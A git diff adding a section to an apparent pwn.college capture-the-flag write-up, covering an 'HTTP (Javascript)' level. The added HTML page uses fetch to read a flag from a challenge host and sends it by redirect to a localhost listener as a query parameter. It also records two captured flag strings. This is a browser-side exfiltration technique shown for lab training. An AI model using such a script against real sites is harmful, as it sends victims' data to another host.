@@ -613,8 +613,30 @@ in another terminal i started /challenge/client and i got the flag \
 ### The flag is pwn.college{YU-F7kcKTdAGYxz2CwKkA6pYO0J.0lNxATNxwCMwQjN0IzW}
 
 ## HTTP (Javascript)
+In this level we need to send a simple get request to the local host using `fetch`\
+function and retrive it and print it for that i have used the code
+```
+<!DOCTYPE html>
+<html>
+<head>
+    <title>JavaScript Redirect</title>
+</head>
+<body>
 
-### The flag is
+<script>
+fetch("http://challenge.localhost/submission")
+    .then(response => response.text())
+    .then(flag => {
+        window.location = "http://localhost:1337/?flag=" + flag;
+});
+</script>
+
+</body>
+</html>
+```
+and after checking the log i got the flag
+
+### The flag is pwn.college{MtOH7wj5ha7FQ9OoBkwUFteObKk.01NxATNxwiM3UDNwIzW}
 
 ## HTTP Get Parameters (Javascript)
 
